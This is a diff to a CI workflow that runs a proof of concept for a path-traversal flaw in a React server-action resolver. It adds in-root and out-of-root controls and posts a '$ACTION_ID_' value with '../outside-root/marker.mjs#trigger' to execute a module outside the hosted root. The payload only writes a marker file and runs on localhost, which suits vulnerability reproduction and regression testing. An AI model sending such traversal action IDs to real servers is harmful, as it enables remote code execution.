@@ -88,6 +88,12 @@ jobs:
           }
           EOF
 
+          cat > /tmp/esm01-lab/app-root/inside.mjs <<'EOF'
+          import {writeFileSync} from 'node:fs';
+          writeFileSync(process.env.ESM01_INSIDE_MARKER, 'IN_ROOT_MODULE_EXECUTED\\n');
+          export function trigger() { return 'IN_ROOT_MODULE_EXECUTED'; }
+          EOF
+
           cat > /tmp/esm01-http-poc.mjs <<'EOF'
           import {createServer} from 'node:http';
           import {readFileSync, existsSync} from 'node:fs';
@@ -104,9 +110,10 @@ jobs:
           const lab = '/tmp/esm01-lab';
           const appRoot = path.join(lab, 'app-root');
           const baseURL = pathToFileURL(appRoot + path.sep).href;
-          const marker = path.join(lab, 'marker.txt');
-          process.env.ESM01_MARKER = marker;
-          const actionId = baseURL + '../outside-root/marker.mjs#trigger';
+          const outsideMarker = path.join(lab, 'marker.txt');
+          const insideMarker = path.join(lab, 'inside-marker.txt');
+          process.env.ESM01_MARKER = outsideMarker;
+          process.env.ESM01_INSIDE_MARKER = insideMarker;
 
           const server = createServer(async (req, res) => {
             if (req.method !== 'POST' || req.url !== '/action') {
@@ -124,30 +131,58 @@ jobs:
               const result = await action();
               res.writeHead(200, {'content-type': 'text/plain'}).end(String(result));
             } catch (error) {
-              res.writeHead(500, {'content-type': 'text/plain'}).end(error.stack || error.message);
+              res.writeHead(500, {'content-type': 'text/plain'}).end(error.message);
             }
           });
 
           await new Promise(resolve => server.listen(0, '127.0.0.1', resolve));
           const address = server.address();
-          const body = new URLSearchParams([['$ACTION_ID_' + actionId, '']]);
-          const response = await fetch('http://127.0.0.1:' + address.port + '/action', {
-            method: 'POST',
-            headers: {'content-type': 'application/x-www-form-urlencoded'},
-            body,
-          });
-          const text = await response.text();
-          await new Promise(resolve => server.close(resolve));
-
-          console.log('HTTP_STATUS=' + response.status);
-          console.log('HTTP_BODY=' + text);
-          console.log('OUTSIDE_MARKER_EXISTS=' + existsSync(marker));
-          if (!response.ok || !text.includes('OUTSIDE_ROOT_MODULE_EXECUTED') ||
-              !existsSync(marker) ||
-              !readFileSync(marker, 'utf8').includes('OUTSIDE_ROOT_MODULE_EXECUTED')) {
-            throw new Error('REAL_REACT_HTTP_RCE_MARKER_TEST_FAILED');
+          async function post(actionId) {
+            const body = new URLSearchParams([['$ACTION_ID_' + actionId, '']]);
+            const response = await fetch('http://127.0.0.1:' + address.port + '/action', {
+              method: 'POST',
+              headers: {'content-type': 'application/x-www-form-urlencoded'},
+              body,
+            });
+            return {status: response.status, body: await response.text()};
           }
-          console.log('RESULT=CONFIRMED_REAL_COMPILED_REACT_HTTP_MODULE_EXECUTION');
+
+          try {
+            // Positive control: a legitimate module under the configured root loads.
+            const inside = await post(baseURL + 'inside.mjs#trigger');
+            console.log('IN_ROOT_STATUS=' + inside.status);
+            console.log('IN_ROOT_BODY=' + inside.body);
+            if (inside.status !== 200 || !inside.body.includes('IN_ROOT_MODULE_EXECUTED') ||
+                !existsSync(insideMarker) ||
+                !readFileSync(insideMarker, 'utf8').includes('IN_ROOT_MODULE_EXECUTED')) {
+              throw new Error('IN_ROOT_POSITIVE_CONTROL_FAILED');
+            }
+
+            // Negative control: an absolute URL outside the root is rejected.
+            const directOutside = await post(pathToFileURL(path.join(lab, 'outside-root/marker.mjs')).href + '#trigger');
+            console.log('DIRECT_OUTSIDE_STATUS=' + directOutside.status);
+            console.log('DIRECT_OUTSIDE_BODY=' + directOutside.body);
+            if (directOutside.status !== 500 ||
+                !directOutside.body.includes('outside the hosted root')) {
+              throw new Error('DIRECT_OUTSIDE_NEGATIVE_CONTROL_FAILED');
+            }
+
+            // Exploit case: raw prefix passes, but URL resolution escapes the root.
+            const traversal = await post(baseURL + '../outside-root/marker.mjs#trigger');
+            console.log('TRAVERSAL_STATUS=' + traversal.status);
+            console.log('TRAVERSAL_BODY=' + traversal.body);
+            console.log('OUTSIDE_MARKER_EXISTS=' + existsSync(outsideMarker));
+            if (traversal.status !== 200 ||
+                !traversal.body.includes('OUTSIDE_ROOT_MODULE_EXECUTED') ||
+                !existsSync(outsideMarker) ||
+                !readFileSync(outsideMarker, 'utf8').includes('OUTSIDE_ROOT_MODULE_EXECUTED')) {
+              throw new Error('OUTSIDE_ROOT_TRAVERSAL_REPRODUCTION_FAILED');
+            }
+
+            console.log('RESULT=CONFIRMED_COMPILED_REACT_HTTP_OUTSIDE_ROOT_MODULE_EXECUTION_WITH_CONTROLS');
+          } finally {
+            await new Promise(resolve => server.close(resolve));
+          }
           EOF
 
           node --experimental-specifier-resolution=node --conditions=react-server /tmp/esm01-http-poc.mjs
